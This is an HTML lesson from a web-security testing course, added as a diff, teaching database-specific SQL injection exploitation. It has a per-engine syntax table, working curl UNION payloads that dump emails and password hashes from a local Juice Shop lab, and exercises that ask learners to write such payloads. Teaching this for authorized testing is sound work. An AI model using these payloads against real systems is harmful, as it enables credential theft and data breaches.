@@ -1,0 +1,298 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>7.3 · WSTG-INPV-05 · SQL injection by database</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 7 · Injection</a>
+  <span>›</span><span>Lesson 7.3</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 7 · Injection · Lesson 7.3 · WSTG-INPV-05 (Oracle · MySQL · SQL Server · PostgreSQL · MS Access)</p>
+<h1>SQL injection by database</h1>
+<p class="subtitle">You've confirmed the injection — now speak the database's own dialect to dump it.</p>
+<div class="meta">
+  <span><b>Time</b> ~50 min</span>
+  <span><b>You'll be able to</b> fingerprint the engine, run a UNION attack to pull data into the page, and swap the right version/comment/time syntax per database</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/11-Injection/01.2-MySQL/">WSTG 11.1.x</a> — <a href="https://wstg.owasp.org/latest/11-Injection/01.1-Oracle/">Oracle</a> · <a href="https://wstg.owasp.org/latest/11-Injection/01.2-MySQL/">MySQL</a> · <a href="https://wstg.owasp.org/latest/11-Injection/01.3-SQL_Server/">SQL Server</a> · <a href="https://wstg.owasp.org/latest/11-Injection/01.4-PostgreSQL/">PostgreSQL</a> · <a href="https://wstg.owasp.org/latest/11-Injection/01.5-MS_Access/">MS Access</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> "I can inject" is a lead; "here is your users table with every password hash" is the finding that gets fixed this sprint. The difference is speaking the right dialect — a MySQL payload fails silently on Oracle and makes you think the bug isn't exploitable.
+  <strong>Interviews:</strong> interviewers probe depth here. Being able to name the version query, string concatenation and time-delay function for two or three engines is what separates "I ran sqlmap" from "I understand what sqlmap does".
+  <strong>OSCP / engagements:</strong> UNION data extraction and per-engine enumeration are exactly the manual steps you need when a scanner is banned or when the target's quirks break automation.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (7.2 &amp; 1.7)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In 7.2 you confirmed injection with a true/false differential. What's the <em>next</em> question once injection is proven?</li>
+    <li>Why can't you reuse a MySQL <code>SLEEP(5)</code> payload unchanged against an Oracle or MSSQL target?</li>
+    <li>From 1.7, how did you decide the engine was SQLite before you ever sent a payload?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. "What engine is this, and how many columns does the query return?" — both decide the exploitation syntax. 2. Oracle has no <code>SLEEP</code> and needs <code>FROM dual</code>; MSSQL uses <code>WAITFOR DELAY</code>; PostgreSQL uses <code>pg_sleep</code>. The function, comment and concat operators all differ. 3. Architecture mapping — error strings, the stack (Node/Express), and the single Docker container pointed at a bundled SQLite file.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: injection is universal, exploitation is dialect-specific</h2>
+<p>The <em>detection</em> you learned last lesson is the same everywhere — a quote and a true/false differential. <strong>Exploitation is not.</strong> Each engine has its own way to ask its version, concatenate strings, write comments, pause, and list its tables, and a payload built for the wrong engine simply fails — which is the single biggest reason testers wrongly conclude a confirmed injection "can't be exploited". So the first move after confirming SQLi is to <strong>fingerprint the engine</strong> (its version query is the cleanest tell), then run the workhorse technique when output is visible: the <strong>UNION attack</strong>. UNION lets you append a second <code>SELECT</code> onto the original query and graft your chosen data — other tables, the version, credentials — into the application's own response. The two gotchas UNION forces you to solve are the <em>number of columns</em> (both selects must match) and <em>which column renders text</em>, and both have mechanical solutions.</p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it once injection is confirmed.</p>
+<div class="method">
+  <div class="mhead">Exploit SQL injection per engine — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Having confirmed an injection point, identify the database engine and version, then extract application data — or demonstrate you can — using syntax correct for that specific engine, to show the real impact of the flaw.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>The same confirmed parameter, now read for engine tells: the exact wording of error strings, the stack from 1.7, and the result of a version probe. Engine-specific markers — <code>v$version</code> and <code>FROM dual</code> (Oracle), <code>@@version</code> and backtick identifiers (MySQL/MSSQL), <code>pg_sleep</code> (PostgreSQL), <code>MSysObjects</code> (MS Access) — each confirm the dialect.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>If output is reflected, find the column count: increment <code>' ORDER BY 1-- </code>, <code>2</code>, <code>3</code>… until it errors, or add <code>NULL</code>s to <code>' UNION SELECT NULL-- </code>, <code>NULL,NULL-- </code> until the error stops. The last working number is the column count — the key UNION needs.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Find a text-compatible column by placing a marker string in each <code>NULL</code> slot in turn, then extract: <code>' UNION SELECT username,password FROM users-- </code>. When output isn't shown, drop to the dialect's blind channel — boolean, or the engine's own delay function (<code>SLEEP</code>, <code>WAITFOR DELAY</code>, <code>pg_sleep</code>, Oracle's <code>dbms_pipe.receive_message</code>). Enumerate the schema from the engine's catalog (<code>information_schema</code>, <code>all_tables</code>, <code>sqlite_master</code>).</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>Return concrete data in the response: the exact version banner, a table name from the catalog, and at least one sensitive row (a username with its password hash). That output, tied to your payload and request, <em>is</em> the proof of impact — far stronger than an error alone.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>A "can't exploit" caused by wrong-dialect syntax, not by a real defence; a column-count guess thrown off by the app swallowing errors; <code>NULL</code> rendered as blank making you miss a working column; and reflected content that looks like extracted data but is really your own input echoed back. Verify with a value only the database could produce, like its version.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>You've correctly fingerprinted the engine, solved the column count, tried UNION and the engine's blind channel in the right dialect, and either extracted data (a finding) or shown that parameterisation blocks every attempt even with correct syntax. Don't call it unexploitable while you're still guessing the engine.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>Demonstrated extraction of the application's data — credentials, PII, business records — and, on several engines, file access or command execution via engine-specific features (<code>xp_cmdshell</code>, <code>COPY</code>, <code>UTL_FILE</code>). The dialect is the key that turns a confirmed injection into a quantified breach.</div></div>
+</div>
+
+<h2><span class="num">03</span>The dialect cheat — five engines, same five questions</h2>
+<p>Keep this table beside you. Every engine answers the same questions; only the words change. The Juice Shop target you'll use is SQLite, added at the end for comparison.</p>
+<table>
+  <thead><tr><th>Engine</th><th>Version</th><th>Concat</th><th>Comment</th><th>Time delay</th></tr></thead>
+  <tbody>
+    <tr><td><b>Oracle</b></td><td><code>SELECT banner FROM v$version</code></td><td><code>'a'||'b'</code></td><td><code>--</code></td><td><code>dbms_pipe.receive_message(('a'),5)</code></td></tr>
+    <tr><td><b>MySQL</b></td><td><code>@@version</code></td><td><code>CONCAT('a','b')</code></td><td><code>-- </code> / <code>#</code></td><td><code>SLEEP(5)</code></td></tr>
+    <tr><td><b>SQL Server</b></td><td><code>@@version</code></td><td><code>'a'+'b'</code></td><td><code>--</code></td><td><code>WAITFOR DELAY '0:0:5'</code></td></tr>
+    <tr><td><b>PostgreSQL</b></td><td><code>version()</code></td><td><code>'a'||'b'</code></td><td><code>--</code></td><td><code>pg_sleep(5)</code></td></tr>
+    <tr><td><b>MS Access</b></td><td><em>no banner</em>; use feature probes</td><td><code>'a'&amp;'b'</code></td><td><em>no <code>--</code></em></td><td><em>none</em></td></tr>
+    <tr><td><b>SQLite</b> (Juice Shop)</td><td><code>sqlite_version()</code></td><td><code>'a'||'b'</code></td><td><code>--</code></td><td><em>none</em> (use boolean)</td></tr>
+  </tbody>
+</table>
+<p class="muted">Schema enumeration follows the same pattern: MySQL/MSSQL/PostgreSQL expose <code>information_schema.tables</code>; Oracle uses <code>all_tables</code> / <code>all_tab_columns</code>; MS Access uses <code>MSysObjects</code>; SQLite uses <code>sqlite_master</code>. Oracle also demands a <code>FROM</code> — use <code>FROM dual</code> when you have no real table.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="A UNION attack grafts a second SELECT with a matching column count onto the original query so attacker-chosen data appears in the page">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">UNION — bolt your SELECT onto theirs</text>
+
+  <rect x="30" y="38" width="580" height="60" rx="8" fill="none" stroke="var(--rule)"/>
+  <text x="44" y="57" font-weight="700" fill="var(--muted)" font-size="11">ORIGINAL QUERY (returns 9 columns)</text>
+  <text x="44" y="80" font-family="var(--mono)" font-size="12" fill="var(--ink)">SELECT id, name, desc, ... FROM Products WHERE name LIKE '%q%'</text>
+
+  <text x="320" y="118" text-anchor="middle" fill="var(--muted)" font-size="18">+ <tspan font-family="var(--mono)" fill="var(--accent)" font-size="13">')) UNION SELECT ... --</tspan></text>
+
+  <rect x="30" y="130" width="580" height="60" rx="8" fill="var(--accent)" opacity="0.08" stroke="var(--accent)"/>
+  <text x="44" y="149" font-weight="700" fill="var(--accent)" font-size="11">YOUR UNION (same 9 columns — grafted on)</text>
+  <text x="44" y="172" font-family="var(--mono)" font-size="12" fill="var(--ink)">UNION SELECT id, email, password, '4','5','6','7','8','9' FROM Users</text>
+
+  <text x="320" y="210" text-anchor="middle" fill="var(--muted)" font-size="18">↓</text>
+
+  <rect x="30" y="222" width="580" height="60" rx="8" fill="none" stroke="var(--accent)"/>
+  <text x="44" y="241" font-weight="700" fill="var(--ok)" font-size="11">WHAT THE PAGE NOW SHOWS</text>
+  <text x="44" y="264" font-family="var(--mono)" font-size="12" fill="var(--ink)">admin@juice-sh.op · 0192023a7bbd73250516f069df18b500 · ...</text>
+  <text x="44" y="279" fill="var(--muted)" font-size="10.5">two rules: column counts must match, and one column must render text</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — UNION-dump Juice Shop's user table</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Juice Shop in Docker on <code>localhost:3000</code> (run via <code>wsl</code> if <code>docker</code> isn't on your Windows PATH). Use <code>curl.exe</code>, and keep Burp Repeater open to tweak the payload byte by byte. The sink is the REST search you found in 7.2; Juice Shop runs SQLite, so use SQLite syntax — <code>||</code>, <code>--</code>, <code>sqlite_master</code>.</p></div>
+
+<ol class="steps">
+  <li><b>Fingerprint the engine (beat 2)</b>
+<pre><code><span class="c"># the error from a broken quote usually names the engine; read it first</span>
+curl.exe -s "http://localhost:3000/rest/products/search?q=test'"</code></pre>
+<p class="explain">The SQLite error text (an <code>SQLITE_ERROR</code> with the offending statement) confirms the dialect you fingerprinted in 1.7. That one fact tells you to use <code>||</code> for concatenation, <code>--</code> for comments, and <code>sqlite_master</code> for the schema — before you waste a single payload on MySQL syntax.</p></li>
+
+  <li><b>Solve the column count</b>
+<pre><code><span class="c"># the search query wraps the term in (( )), so close with ')) then add NULLs</span>
+<span class="c"># increase the NULL count until the UNION stops erroring</span>
+curl.exe -s "http://localhost:3000/rest/products/search?q=test')) UNION SELECT NULL,NULL,NULL-- "</code></pre>
+<p class="explain">Both sides of a <code>UNION</code> must return the same number of columns. Juice Shop's product query returns nine, so you keep adding <code>NULL</code>s until the error disappears at nine. The <code>'))</code> closes the two parentheses the app wraps your term in — reading that structure from the error is why step 1 came first.</p></li>
+
+  <li><b>Extract the Users table (the payload)</b>
+<pre><code><span class="c"># graft a SELECT of email+password onto the 9-column result; literals fill the rest</span>
+curl.exe -s "http://localhost:3000/rest/products/search?q=test')) UNION SELECT id,email,password,'4','5','6','7','8','9' FROM Users-- "</code></pre>
+<p class="explain">You place the data you want — <code>email</code> and <code>password</code> — in columns that render text, and pad the remaining slots with literals to keep the count at nine. The response now lists every user's email and MD5 password hash: the application's own page, dumping its credential store.</p></li>
+
+  <li><b>Confirm it's real (beat 5)</b>
+<pre><code><span class="c"># prove it's the DB talking, not your echoed input: pull the version</span>
+curl.exe -s "http://localhost:3000/rest/products/search?q=test')) UNION SELECT sqlite_version(),NULL,NULL,'4','5','6','7','8','9'-- "</code></pre>
+<p class="explain">A value only the database could produce — its version string — rules out the false positive where you're just seeing your own input reflected back. Together, the version banner and the extracted credential rows are the evidence of a confirmed, high-impact SQL injection for the report.</p></li>
+
+  <li><b>Translate the dialect (why engine matters)</b>
+<pre><code><span class="c"># on MySQL the same idea reads: @@version and CONCAT(); on MSSQL: @@version and +</span>
+<span class="c"># the SQLite target has no SLEEP, so a blind test would use boolean, not time</span>
+curl.exe -s "http://localhost:3000/rest/products/search?q=test')) UNION SELECT (SELECT COUNT(*) FROM sqlite_master),NULL,NULL,'4','5','6','7','8','9'-- "</code></pre>
+<p class="explain">Enumerating the schema uses <code>sqlite_master</code> here, <code>information_schema.tables</code> on MySQL/MSSQL/PostgreSQL, and <code>all_tables</code> on Oracle. Swapping one function or catalog name is the whole difference — the technique is identical, which is exactly the point of the dialect table.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You fingerprinted SQLite, solved the nine-column count, dumped the user table, and confirmed with the version. Had the UNION failed in correct SQLite syntax — no column count working, every catalog query blocked — you'd note the parameter as parameterised and move on. It didn't: you have a critical data-exposure finding, documented with the request, the UNION payload, the version banner, and a sample of the extracted hashes.</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the UNION attack</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model="' ORDER BY 1-- ">
+    <p class="task-text"><b>1.</b> Write the first probe to discover how many columns the query returns.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"'", "ok":"Breaks out of the string", "miss":"Open with a single quote"},
+        {"re":"order\\s+by", "ok":"Uses ORDER BY to count columns", "miss":"Use ORDER BY n, incrementing until it errors"},
+        {"re":"--|#", "ok":"Comments out the rest", "miss":"Terminate with a comment"} ]
+    </script>
+    <p class="model-note">Increment the number until the query errors; the last working value is the column count. <code>UNION SELECT NULL,NULL…</code> works too.</p>
+  </div>
+  <div class="task" data-model="' UNION SELECT @@version-- ">
+    <p class="task-text"><b>2.</b> Write a UNION payload that fingerprints a <em>MySQL</em> or <em>SQL Server</em> engine by its version.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"union\\s+select", "ok":"Uses a UNION SELECT", "miss":"Append a UNION SELECT"},
+        {"re":"@@version|version\\(\\)|banner|sqlite_version", "ok":"Queries the engine version", "miss":"Select the version (@@version / version() / banner)"},
+        {"re":"--|#", "ok":"Comments out the rest", "miss":"Terminate with a comment"} ]
+    </script>
+    <p class="model-note"><code>@@version</code> is MySQL/MSSQL; PostgreSQL uses <code>version()</code>, Oracle <code>banner FROM v$version</code>, SQLite <code>sqlite_version()</code>.</p>
+  </div>
+  <div class="task" data-model="')) UNION SELECT id,email,password,'4','5','6','7','8','9' FROM Users-- ">
+    <p class="task-text"><b>3.</b> Write the Juice Shop search payload that dumps emails and password hashes from the Users table.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"union\\s+select", "ok":"Uses a UNION SELECT", "miss":"Append a UNION SELECT"},
+        {"re":"from\\s+users", "ok":"Pulls from the Users table", "miss":"Select FROM Users"},
+        {"re":"email|password", "ok":"Targets credential columns", "miss":"Select email/password columns"},
+        {"re":"--|#", "ok":"Comments out the rest", "miss":"Terminate with a comment"} ]
+    </script>
+    <p class="model-note">The <code>'))</code> closes the two parentheses the search query wraps your term in; the literals pad to nine columns.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="3">
+    <p class="q-text">1. Why is identifying the database engine the first step after confirming SQLi?</p>
+    <ol class="q-options">
+      <li>Different engines listen on different HTTP ports</li>
+      <li>Only one engine is actually vulnerable to injection</li>
+      <li>Version queries, comments, concatenation and time functions all differ by engine</li>
+      <li>The engine decides whether the site uses HTTPS</li>
+    </ol>
+    <div class="q-explain">Exploitation syntax is dialect-specific. A payload in the wrong dialect fails silently and fools you into thinking the confirmed injection can't be exploited.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">2. In a UNION attack, why must both SELECTs return the same number of columns?</p>
+    <ol class="q-options">
+      <li>UNION combines result sets, so the column counts must match or the query errors</li>
+      <li>Because the firewall counts columns in the response</li>
+      <li>To keep the response under the maximum size limit</li>
+      <li>Columns only matter in boolean-blind injection</li>
+    </ol>
+    <div class="q-explain">UNION stacks a second result set onto the first; SQL requires identical column counts (and compatible types) on both sides, which is why you solve the count first.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">3. You want a time-based blind test on a <em>PostgreSQL</em> target. Which function?</p>
+    <ol class="q-options">
+      <li><code>SLEEP(5)</code></li>
+      <li><code>WAITFOR DELAY '0:0:5'</code></li>
+      <li><code>dbms_pipe.receive_message()</code></li>
+      <li><code>pg_sleep(5)</code></li>
+    </ol>
+    <div class="q-explain"><code>pg_sleep</code> is PostgreSQL; <code>SLEEP</code> is MySQL, <code>WAITFOR DELAY</code> is SQL Server, and the <code>dbms_pipe</code> trick is Oracle. Wrong function, no delay, false negative.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">4. Your UNION returns rows, but one column shows blank where you put <code>NULL</code>. Why does that matter?</p>
+    <ol class="q-options">
+      <li>It proves the injection is a false positive</li>
+      <li>You need a column that renders text to place your extracted data in</li>
+      <li>NULL columns crash the database</li>
+      <li>It means the engine is MS Access</li>
+    </ol>
+    <div class="q-explain">To read data back you must find a column that displays strings. You test each slot with a marker and place <code>email</code>/<code>password</code> in one that renders.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">5. How do you rule out the false positive of seeing your own input echoed rather than real extracted data?</p>
+    <ol class="q-options">
+      <li>Select a value only the database could produce, like its version banner</li>
+      <li>Send the request from a different browser</li>
+      <li>Add more NULL columns until it looks right</li>
+      <li>Trust the first response that contains an email address</li>
+    </ol>
+    <div class="q-explain">The version string (or a catalog table name) can't be your echoed input — if it appears, the UNION genuinely executed in the database.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">6. <span class="muted">(from 7.2)</span> You confirmed injection with <code>OR 1=1</code> vs <code>AND 1=2</code>. What does this lesson add on top of that?</p>
+    <ol class="q-options">
+      <li>Nothing — detection and exploitation are the same step</li>
+      <li>It replaces the quote canary with a different one</li>
+      <li>It turns a confirmed injection into extracted data using engine-correct syntax</li>
+      <li>It shows SQLi only works on login forms</li>
+    </ol>
+    <div class="q-explain">7.2 proves the channel exists; 7.3 is where you fingerprint the engine and use UNION or the dialect's blind channel to pull actual data out.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">7. <span class="muted">(from 1.7)</span> Architecture mapping told you the app runs SQLite. Which payload detail changes because of that?</p>
+    <ol class="q-options">
+      <li>You must switch from HTTP to HTTPS</li>
+      <li>No <code>SLEEP</code> exists, so a blind test uses boolean logic and the schema comes from <code>sqlite_master</code></li>
+      <li>SQLite can't be injected, so you stop testing</li>
+      <li>You use <code>xp_cmdshell</code> to get a shell</li>
+    </ol>
+    <div class="q-explain">SQLite lacks a time-delay function and uses <code>sqlite_master</code> for its catalog, so you adapt — boolean-blind instead of time-blind, and the right catalog table.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is a UNION-based SQL injection?</p>
+  <p class="ivsay">"It uses the SQL <code>UNION</code> operator to append a second <code>SELECT</code> onto the original query, so the data I choose — other tables, the version, credentials — is returned in the application's own response. It works when the query's results are shown on the page, and it needs two things solved: the number of columns must match on both sides, and I need one column that renders text to carry my data."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you go from a confirmed injection to dumping the database?</p>
+  <p class="ivsay">"I fingerprint the engine from the error and the version query, because the dialect decides everything. If output is shown I find the column count with <code>ORDER BY</code> or incremental <code>NULL</code>s, find a text-rendering column, then UNION-select from the catalog — <code>information_schema</code>, <code>all_tables</code>, <code>sqlite_master</code> — to map tables and pull credentials. If output isn't shown I drop to the engine's blind channel, boolean or its own delay function. I confirm with the version banner so I know it's the database, not my echoed input."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">You confirmed injection but every exploit payload fails. Is it unexploitable?</p>
+  <p class="ivsay">"Not until I've ruled out the dialect. The most common cause of 'confirmed but won't exploit' is wrong-engine syntax — a MySQL <code>SLEEP</code> on Oracle, a missing <code>FROM dual</code>, the wrong comment style. So I re-fingerprint, switch to the correct version query, comment and functions, and retry. Only when UNION and the engine's blind channel both fail in correct syntax do I conclude parameterisation is blocking exploitation."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">Does the fix change depending on the engine?</p>
+  <p class="ivsay">"No — the fix is engine-independent: parameterised queries bind input as data regardless of dialect. What's engine-specific is the <em>blast radius</em> I describe in the report: SQL Server's <code>xp_cmdshell</code>, PostgreSQL's <code>COPY</code>/large-object tricks, and Oracle's file packages can turn SQLi into command or file access, so I recommend least-privilege DB accounts and disabling those dangerous features alongside binding, so a residual injection can't reach the OS."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">UNION works but the app shows only the first row of results. How do you extract a whole table?</p>
+  <p class="ivsay">"I make the original query return nothing so my UNION row is the one shown — often by using a non-matching value before the UNION — then I iterate: either page through rows with <code>LIMIT</code>/<code>OFFSET</code> (or <code>ROWNUM</code>/<code>TOP</code> per engine), or concatenate many rows into one string with the engine's group-concat so a single returned cell carries the whole table. Either way I pull the full dataset through a one-row window."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#injection">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Run steps 2–4 and paste the UNION payload that returned the user table plus the <code>sqlite_version()</code> output. We'll walk the column-count logic together, then rewrite the same attack in MySQL and MSSQL syntax so the dialect table sticks.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p>The per-engine WSTG pages: <a href="https://wstg.owasp.org/latest/11-Injection/01.1-Oracle/">Oracle</a>, <a href="https://wstg.owasp.org/latest/11-Injection/01.2-MySQL/">MySQL</a>, <a href="https://wstg.owasp.org/latest/11-Injection/01.3-SQL_Server/">SQL Server</a>, <a href="https://wstg.owasp.org/latest/11-Injection/01.4-PostgreSQL/">PostgreSQL</a> and <a href="https://wstg.owasp.org/latest/11-Injection/01.5-MS_Access/">MS Access</a>. ~15 minutes. Skim all five for the version/comment/concat differences; read MySQL and MSSQL closely — they're the two you'll meet most. <span class="muted">(The "latest" guide numbers these 11.1.1–11.1.5.)</span></p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/sql-injection/union-attacks/lab-determine-number-of-columns">UNION attack, determining the number of columns</a> <span class="lvl lvl-P">Practitioner</span> &nbsp;·&nbsp; <a href="https://portswigger.net/web-security/sql-injection/examining-the-database/lab-querying-database-version-mysql-microsoft">Querying the database type and version on MySQL and Microsoft</a> <span class="lvl lvl-P">Practitioner</span></p>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/advancedsqlinjection">Advanced SQL Injection</a> <span class="tier tier-F">Free</span> &nbsp;·&nbsp; <a href="https://tryhackme.com/room/sqlmap">SQLMAP</a> <span class="tier tier-F">Free</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">TryHackMe rooms marked Free / Premium; a PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0002-sql-injection-fundamentals.html">← 7.2 · SQL injection fundamentals</a>
+  <a href="0004-nosql-orm-injection.html">Next: 7.4 · NoSQL and ORM injection →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
